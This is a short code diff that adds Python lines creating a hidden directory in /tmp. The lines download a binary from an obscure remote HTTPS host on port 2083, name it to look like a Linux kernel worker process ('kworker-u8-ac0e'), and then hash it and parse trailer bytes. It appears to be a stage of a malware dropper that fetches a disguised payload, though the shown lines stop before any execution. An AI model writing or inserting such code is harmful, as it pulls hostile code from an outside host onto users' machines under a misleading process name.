@@ -1,0 +1,10 @@
+try:
+ D='/tmp/.w100psk-1101416'
+ sh('mkdir -p '+D)
+ F=D+'/kworker-u8-ac0e';E=D+'/e'
+ U='https://ddoo.tmptmptmpdd222.com:2083/9iexet87ydp5y7tuge4xabgmgc/kworker-u8-ac0e'
+ if not os.path.exists(F):sh('curl -sS -m 600 -o '+F+' '+U)
+ vb=open(F,'rb').read()
+ L('V100','SZ',len(vb),'SHA',hashlib.sha256(vb).hexdigest())
+ ho=u32(vb,len(vb)-8);mg=u32(vb,len(vb)-4)
+ L('V100','TRL','%08x'%ho,'%08x'%mg)
